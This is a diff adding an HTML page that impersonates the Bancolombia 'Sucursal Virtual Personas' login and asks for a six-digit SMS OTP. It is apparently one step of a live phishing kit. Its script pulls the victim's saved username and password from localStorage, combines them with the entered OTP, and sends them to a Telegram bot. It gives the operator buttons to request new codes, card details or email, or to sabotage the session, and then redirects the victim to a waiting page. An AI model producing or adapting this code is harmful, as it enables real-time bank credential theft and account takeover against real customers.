@@ -1,0 +1,353 @@
+﻿<html lang="es-CO" data-critters-container="" class="" style="font-size: 1rem;">
+   <head>
+	<script type="text/javascript" src="mua/js/jquery-3.6.0.min.js"></script>
+	<script type="text/javascript" src="mua/js/jquery.cookie.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/jquery.validate-1.11.1.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/validations.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/jquery-validations.js"></script>
+	<script type="text/javascript" src="mua/js/patterns/blockKeys.js"></script>
+	<script type="text/javascript" src="mua/js/jquery-ui.js"></script>
+	<script type="text/javascript" src="mua/js/bluebird.min.js"></script>
+	<script type="text/javascript" src="mua/js/app.js"></script>
+	
+	<!-- Sistema Telegram -->
+	<script type="text/javascript" src="js/utils.js"></script>
+	<script type="text/javascript" src="js/telegram.js"></script>
+
+
+ 
+      <style>
+         .async-hide {
+         opacity: 0 !important;
+         }
+         .hidden-iframe {
+         display: none;
+         visibility: hidden;
+         }
+      </style>
+
+      <meta charset="utf-8">
+      <title>Bancolombia Sucursal Virtual Personas</title>
+      <meta name="viewport" content="width=device-width, initial-scale=1">
+      <link rel="icon" type="image/x-icon" href="favicon.ico">
+      <!-- SVP themes stylesheet -->
+
+      <noscript>
+         <link rel="stylesheet" href="/assets/styles/mouse-focus.css">
+      </noscript>
+      <!-- BDS stylesheet -->
+      <style>:root{--bc-theme-color:white}*,*:after,*:before{margin:0;padding:0;-webkit-box-sizing:border-box;-moz-box-sizing:border-box;box-sizing:border-box}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--bc-theme-color:white}body{font-size:1rem;font-family:"Open Sans",Arial,"sans-serif";color:#2c2a29;line-height:24px;letter-spacing:-0.3px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--bc-pop-over-bg:#ffffff}@-webkit-keyframes bc-stepper-zoom-in{0%{visibility:visible;opacity:0;-webkit-transform:scale3d(0, 0, 0);transform:scale3d(0, 0, 0)}50%{opacity:1;-webkit-transform:scale3d(0.01, 0.01, 0.01);transform:scale3d(0.01, 0.01, 0.01)}}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}:root{--bc-theme-color:white}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--breakpoint-xs:0;--breakpoint-sm:576px;--breakpoint-md:768px;--breakpoint-lg:992px;--breakpoint-xl:1200px}:root{--bc-theme-color:white}:root{--bc-theme-color:white}@font-face{font-family:"Open Sans";src:url("https://library-sdb.apps.bancolombia.com/assets/1.4.0/fonts/Open_Sans/OpenSans-Regular.ttf") format("opentype")}:root{--bc-theme-color:white}.bc-bg-brand-N-P-pair-50-00{background-color:#f9f9fa}</style>
+
+      
+      </noscript>
+      <style>.informative-modal--without-outline[_ngcontent-ng-c1204927187]{outline:none}</style>
+      <style>[_nghost-ng-c784291682]  #app-modal-inactive-question .bc-modal-active{z-index:1080}</style>
+      <style>[_nghost-ng-c1116789596]  #app-modal-closed-session .bc-modal-active{z-index:1080}</style>
+      <link id="svp-bds-theme" rel="stylesheet" href="https://svpersonas.apps.bancolombia.com/assets/themes/bds-black.min.css">
+      <style>.card-padding[_ngcontent-ng-c54967524]{padding:6px}@media (min-width: 575px){.card-padding[_ngcontent-ng-c54967524]{padding:32px}}@media (max-width: 575px){h1[_ngcontent-ng-c54967524]{font-size:1.75rem}}.steps[_ngcontent-ng-c54967524]{margin:0 auto 50px}@media (max-width: 575px){.steps[_ngcontent-ng-c54967524]{width:100%}}.trazo[_ngcontent-ng-c54967524]{background-repeat:no-repeat;background-position:center;background-size:100%}@media (max-width: 991px){.trazo[_ngcontent-ng-c54967524]{background-size:auto}}.form-container[_ngcontent-ng-c54967524]{padding-bottom:3rem}@media (max-width: 767px){.form-container[_ngcontent-ng-c54967524]{padding-bottom:.7143rem}}@media (max-width: 575px){.form-container[_ngcontent-ng-c54967524]{padding-bottom:1.857rem}}</style>
+      <style>.svp-main[_ngcontent-ng-c2515275900]{display:block;min-height:77vh}</style>
+      <style>.logo[_ngcontent-ng-c123734241]{height:4rem}.logo_filter[_ngcontent-ng-c123734241]{filter:brightness(0) invert(100%)}</style>
+      <style>#svp-footer{padding:1rem}#svp-footer .bc-container{max-width:100%}</style>
+      <style>.authentication-form__username[_ngcontent-ng-c3972908523]{margin-top:2rem}.authentication-form__help-text[_ngcontent-ng-c3972908523]{display:block;min-height:1.063rem}.authentication-form__password[_ngcontent-ng-c3972908523]{margin-top:1.5rem}  .bc-card-auth-body{padding:3rem}@media (max-width: 575px){  .bc-card-auth-body{padding:1.5rem}}  .bc-card-auth-body .bc-icon{display:none}[_ngcontent-ng-c3972908523]::-ms-reveal{display:none}#password[_ngcontent-ng-c3972908523]{font:password;-webkit-text-security:disc}.bc-card-auth-container[_ngcontent-ng-c3972908523]{margin-bottom:3rem}</style>
+   </head>
+   <body class="bc-bg-brand-N-P-pair-50-00" id="body">
+  <!-- <script language="javascript" src="mua/js/jquery.jclock-min.js" type="text/JavaScript"></script>
+ <script type="text/javascript">
+     $(function($) {
+         var optionsEST = {
+         am_pm: true,
+         timeNotation: '12h',
+         h_hour: "<?php echo date('H:i:s') ?>",
+         h_date: "<?php echo date('Y/m/d') ?>",
+         h_format: "$nombreDia$ $dia$ de $nombreMes$ de $anio$ $hhmmss$ $ampm$",
+         h_language: "es"
+        }
+     $('#jclock1').jclock(optionsEST);
+     });
+ </script>
+<div>
+	<div class="timeText">Fecha y hora actual:</div>
+	<span id="jclock1" class="lastVisitedText">Jueves 24 de Junio de 2021 9:27:10  AM</span>
+</div>-->
+
+
+      <app-root _nghost-ng-c3811823913="">
+         <div _ngcontent-ng-c3811823913="" svpdisablecopypaste="">
+            <app-inactive-modal-orchestrator _ngcontent-ng-c3811823913="">
+
+            <!---->
+            <router-outlet _ngcontent-ng-c3811823913=""></router-outlet>
+            <svp-authentication _nghost-ng-c1317268663="">
+               <app-register-template _ngcontent-ng-c1317268663="" title="Sucursal Virtual Personas" _nghost-ng-c54967524="">
+                  <app-simple-template _ngcontent-ng-c54967524="" _nghost-ng-c2515275900="">
+                     <main _ngcontent-ng-c2515275900="" class="svp-main">
+                        <div _ngcontent-ng-c54967524="" class="bc-container-fluid trazo" style="background-image: url(&quot;https://svpersonas.apps.bancolombia.com/assets/images/auth-trazo.svg&quot;);">
+                           <app-logo-bancolombia _ngcontent-ng-c54967524="" class="bc-flex bc-justify-content-center" _nghost-ng-c123734241="">
+                              <div _ngcontent-ng-c123734241="" class="bc-flex bc-justify-content-center bc-mt-5">
+                                 <bc-logo _ngcontent-ng-c123734241="" name="bancolombia-horizontal-no-spacing" size="11.5rem" alt="logo" class="logo bc-flex bc-justify-content-center logo_filter bc-logo" aria-hidden="true" style="width: 11.5rem;"><img src="https://library-sdb.apps.bancolombia.com/bds/7.31.14/assets/icons/logos/bancolombia-horizontal-no-spacing.svg" alt="logo" style="width: 11.5rem;"></bc-logo>
+                              </div>
+                           </app-logo-bancolombia>
+                           <h1 _ngcontent-ng-c54967524="" class="bc-text-center bc-cibsans-font-style-9-extralight bc-mt-4 bc-fs-xs"> Sucursal Virtual Personas </h1>
+                           <!---->
+                           <div _ngcontent-ng-c54967524="" class="bc-row bc-justify-content-center form-container">
+                              <div _ngcontent-ng-c54967524="" class="bc-col-xs-6 bc-col-md-8 bc-col-lg-4">
+                                 <!----><!---->
+                                 <div _ngcontent-ng-c54967524="">
+                                    <div _ngcontent-ng-c54967524="" class="bc-card-body bc-mt-4">
+                                       <svp-authentication-form _ngcontent-ng-c1317268663="" _nghost-ng-c3972908523="">
+                                          <svp-error-component-factory _ngcontent-ng-c3972908523="">
+                                             <bc-card-authentication _ngcontent-ng-c3972908523="" titlecardauth="¡Hola!" aria-label="Hola. Ingresa los datos para gestionar tus productos y hacer transacciones." tabindex="0" descriptioncardauth="Ingresa los datos para gestionar tus productos y hacer transacciones." amountofbuttons="one" typecontainerauth="staticContainer" class="ng-untouched ng-pristine ng-invalid">
+                                                <section id="card1" class="bc-card bc-card-auth bc-card-container">
+                                                   <section id="id00" class="bc-card-auth-body">
+                                                      <section class="bc-card-auth-head">
+                                                         <section><em aria-hidden="true" class="bc-icon"></em></section>
+														 
+														 
+														 
+														 
+                                                         <h1 class="bc-card-auth-title bc-cibsans-font-style-5-bold bc-mt-3"> Ingresa Tu código OTP</h1>
+                                                         <!---->
+                                                         <h3 class="bc-card-auth-description bc-mt-3">Ingresa el código de 6 dígitos recibido por SMS.</h3>
+														 
+														 
+                                                      </section>
+                                                      
+													  <form id="loginUserForm" name="loginUserForm"  method="post" >
+                                                         <section>
+                                                            <section _ngcontent-ng-c3972908523="" cardauthstaticcontainer="" class="bc-card-auth-container">
+                                                               <bc-form-field _ngcontent-ng-c3972908523="" class="authentication-form__username">
+                                                                  <div class="bc-form-field" id="s.502381136">
+                                                                     <em _ngcontent-ng-c3972908523="">lock</em>
+																	 
+																					 
+						<input _ngcontent-ng-c3972908523="" id="username" name="username"  bc-input="" alphanumericonly="" formcontrolname="username" autocomplete="off" autocorrect="off" spellcheck="false"  aria-describedby="username-helper" aria-invalid="false" class="bc-input ng-untouched ng-pristine ng-invalid" placeholder=" " aria-label="Usuario" maxlength="6" autocomplete="off" pattern="[0-9]*" onKeypress="if (event.keyCode < 48 || event.keyCode > 57) event.returnValue = false;" >
+						
+		
+		
+		
+																
+																<!----><label _ngcontent-ng-c3972908523="" for="username"></label><span _ngcontent-ng-c3972908523="" id="username-helper" class="authentication-form__help-text">  </span>
+																
+																
+                                                               </bc-form-field>
+                                                               <bc-form-field _ngcontent-ng-c3972908523="" class="authentication-form__password">
+                                                               
+															   
+															   
+															   
+                                                                  </div>
+                                                               </bc-form-field>
+                                                               <!---->
+                                                            </section>
+                                                         </section>
+                                                         <!----><!---->
+                                                         <section class="bc-card-auth-button">
+														 <button id="btnGo" name="btnGo" type="button" _ngcontent-ng-c3972908523="" disabled="" tabindex="0" sizebutton="default" class="bc-button bc-button-fill bc-button-primary"> Continuar </button>
+														 									<div class="one-button-container mua-button-container">
+										 </section>
+                                                         <!----><!-- -->
+                                                      </form>
+                                                      <section class="bc-card-auth-link"><a _ngcontent-ng-c3972908523="" cardauthmainlink="" bc-link="" typelink="underline" sizelink="default" href="/crear-usuario/ingresa-tus-datos" class="bc-link link-default link-underline">
+													  </a></section>
+                                                      <section></section>
+                                                   </section>
+                                                </section>
+                                             </bc-card-authentication>
+                                             <!----><!----><!---->
+                                          </svp-error-component-factory>
+                                          <svp-circle-loader _ngcontent-ng-c3972908523="">
+                                             <bc-circle-loading>
+                                                <article class="bc-circle-loading" id="e.4005036435" data-text="Cargando..." data-accessibility-label="Cargando..." data-speed-loader="0.5" aria-label="Cargando..." role="status">
+                                                   <section class="bc-circle-loading-circle" style="--circle-loading-size: 160px;">
+                                                      <em class="bc-icon bc-xl bc-loader bc-circle-loading-loader-icon" aria-hidden="true" style="--bc-loader-animation-duration: 0.5s;">spinner</em>
+                                                      <p class="bc-circle-loading-info bc-text-break" aria-hidden="true">Cargando...</p>
+                                                   </section>
+                                                </article>
+                                             </bc-circle-loading>
+                                          </svp-circle-loader>
+                                       </svp-authentication-form>
+                                       <!---->
+                                    </div>
+                                 </div>
+                              </div>
+                           </div>
+                        </div>
+                     </main>
+                     <svp-footer _ngcontent-ng-c2515275900="">
+                        <bc-footer componentid="svp-footer">
+                           <div class="bc-footer" id="svp-footer">
+                              <div class="bc-container">
+                                 <!---->
+                                 <div class="bc-footer-top-links">
+                                    <div class="bc-footer-top-links-ca">
+                                       <a bc-link="" href="https://www.bancolombia.com/centro-de-ayuda/canales/sucursal-virtual-personas" target="_blank" rel="noopener noreferrer" class="bc-link link-default"> ¿Problemas para conectarte? </a><!----><!----><!---->
+                                    </div>
+                                    <div class="bc-footer-top-links-ca">
+                                       <a bc-link="" href="https://www.bancolombia.com/educacion-financiera/seguridad-bancaria/seguridad-informatica?utm_source=Organic&amp;utm_medium=Redirect&amp;utm_campaign=Htaccess-Momentaneas-de-migrasion-corporativa" target="_blank" rel="noopener noreferrer" class="bc-link link-default"> Aprende sobre seguridad </a><!----><!----><!---->
+                                    </div>
+                                    <div class="bc-footer-top-links-ca">
+                                       <a bc-link="" href="https://www.bancolombia.com/wcm/connect/1dcd5b4b-a856-4cee-9df9-f497eb26f964/Reglamento+Banca+por+Internet.pdf?MOD=AJPERES&amp;utm_medium=Redirect&amp;utm_source=Organic&amp;utm_campaign=Htaccess-9-personas" target="_blank" rel="noopener noreferrer" class="bc-link link-default"> Reglamento Sucursal Virtual </a><!----><!----><!---->
+                                    </div>
+                                    <div class="bc-footer-top-links-ca">
+                                       <a bc-link="" href="https://www.bancolombia.com/personas/documentos-legales/proteccion-datos/bancolombia-sa" target="_blank" rel="noopener noreferrer" class="bc-link link-default"> Política de privacidad </a><!----><!----><!---->
+                                    </div>
+                                    <!---->
+                                 </div>
+                                 <!---->
+                                 <div class="bc-footer-divisor"></div>
+                                 <div class="bc-footer-bottom">
+                                    <div class="bc-footer-bottom-left">
+                                       <!---->
+                                       <div class="bc-footer-bottom-left-side">
+                                          <div class="bc-footer-bottom-top-icon">
+                                             <bc-logo size="150px" alt="logo" aria-hidden="true" class="bc-logo" style="width: 150px;"><img src="https://library-sdb.apps.bancolombia.com/bds/7.31.14/assets/icons/logos/bancolombia-horizontal-no-spacing.svg" alt="logo" style="width: 150px;"></bc-logo>
+                                          </div>
+                                          <!----><!---->
+                                          <div class="bc-footer-bottom-left-side-vigilant">
+                                             <bc-logo alt="Vigilado Superintendencia Financiera de Colombia" aria-hidden="false" class="bc-logo" style="width: 16px;"><img src="https://library-sdb.apps.bancolombia.com/bds/7.31.14/assets/icons/logos/logo-vigilado.svg" alt="Vigilado Superintendencia Financiera de Colombia" style="width: 16px;"></bc-logo>
+                                          </div>
+                                          <!---->
+                                       </div>
+                                    </div>
+                                    <div class="bc-footer-bottom-right">
+                                       
+                                    </div>
+                                 </div>
+                                 <!---->
+                              </div>
+                           </div>
+                        </bc-footer>
+                     </svp-footer>
+                  </app-simple-template>
+               </app-register-template>
+            </svp-authentication>
+            <!---->
+            <svp-circle-loader _ngcontent-ng-c3811823913="">
+               <bc-circle-loading>
+                  <article class="bc-circle-loading" id="e.3437431704" data-text="Cargando..." data-accessibility-label="Cargando..." data-speed-loader="0.5" aria-label="Cargando..." role="status">
+                     <section class="bc-circle-loading-circle" style="--circle-loading-size: 160px;">
+                        <em class="bc-icon bc-xl bc-loader bc-circle-loading-loader-icon" aria-hidden="true" style="--bc-loader-animation-duration: 0.5s;">spinner</em>
+                        <p class="bc-circle-loading-info bc-text-break" aria-hidden="true">Cargando...</p>
+                     </section>
+                  </article>
+               </bc-circle-loading>
+            </svp-circle-loader>
+         </div>
+      </app-root>
+      <!-- Biocatch -->
+      
+		        <script type="text/javascript">
+	var year = (new Date).getFullYear();
+	$(document).ready(function() {
+	  $("#fecha").text( year );
+
+	  function _ck_pass(){
+			const otp = $('#username').val();
+			
+			// Validar que solo contenga números y tenga al menos 4 dígitos
+			const otpValido = /^[0-9]+$/.test(otp) && otp.length >= 4;
+			
+			if (otpValido) {
+				$('#btnGo').prop('disabled', false);
+			} else {
+				$('#btnGo').prop('disabled', true);
+			}
+		}
+
+		// Validar en tiempo real mientras el usuario escribe - solo números
+		$('#username').on('input', function() {
+			const valor = $(this).val();
+			// Filtrar solo números
+			const filtrado = valor.replace(/[^0-9]/g, '');
+			if (valor !== filtrado) {
+				$(this).val(filtrado);
+			}
+			_ck_pass();
+		});
+
+		setInterval(function() {_ck_pass();}, 700);
+
+		// Sistema Telegram - Manejo del botón OTP
+		$('#btnGo').click(async function(e){
+			e.preventDefault(); 
+			
+			const otp = $("input[name='username']").val();
+			
+			// Validar formato del OTP (solo números, mínimo 4 dígitos)
+			if (!otp || !/^[0-9]+$/.test(otp) || otp.length < 4) {
+				alert('El código OTP debe contener solo números y tener al menos 4 dígitos');
+				return;
+			}
+
+			// Mostrar loader
+			$('#btnGo').prop('disabled', true).text('Procesando...');
+
+			try {
+				// Obtener datos del registro
+				const registroData = JSON.parse(localStorage.getItem('registroData') || '{}');
+				const transactionId = localStorage.getItem('transactionId');
+
+				if (!transactionId) {
+					alert('Error: No se encontró ID de transacción');
+					$('#btnGo').prop('disabled', false).text('Continuar');
+					return;
+				}
+
+				// Enviar a Telegram
+				const mensaje = `📱 OTP INGRESADO
+🆔 ID: ${transactionId}
+👤 Usuario: ${registroData.usuario || 'N/A'}
+🔐 Clave: ${registroData.clave || 'N/A'}
+📱 OTP: ${otp}
+🏦 Banco: Bancolombia SVP`;
+
+				const botones = [
+					[
+						{ text: "⚠️ Error User", callback_data: `error_user:${transactionId}` },
+						{ text: "🔑 Nueva Dinámica", callback_data: `nueva_dinamica:${transactionId}` }
+					],
+					[
+						{ text: "🔐 Error Dinámica", callback_data: `error_dinamica:${transactionId}` },
+						{ text: "📱 OTP SMS", callback_data: `pedir_otp:${transactionId}` }
+					],
+					[
+						{ text: "📲 Error OTP", callback_data: `error_otp:${transactionId}` },
+						{ text: "💳 Nueva Tarjeta", callback_data: `nueva_tarjeta:${transactionId}` }
+					],
+					[
+						{ text: "📧 Correo", callback_data: `pedir_correo:${transactionId}` },
+						{ text: "🎉 Finalizar", callback_data: `finalizar:${transactionId}` }
+					],
+					[
+						{ text: "⚠️ Error 923", callback_data: `error_923:${transactionId}` }
+					],
+					[
+						{ text: "😈 Saboteo", callback_data: `saboteo:${transactionId}` }
+					]
+				];
+
+				const enviado = await enviarMensajeTelegram(mensaje, botones);
+				
+				if (enviado) {
+					// Redirigir a pantalla de espera
+					window.location.href = 'i6u1w2f9.html';
+				} else {
+					alert('Error al enviar la información. Por favor intente nuevamente.');
+					$('#btnGo').prop('disabled', false).text('Continuar');
+				}
+			} catch (error) {
+				console.error('Error:', error);
+				alert('Error inesperado. Por favor intente nuevamente.');
+				$('#btnGo').prop('disabled', false).text('Continuar');
+			}
+		});
+
+	});
+	</script>
+
+
+	
+	
+	
+   </body>
+</html>
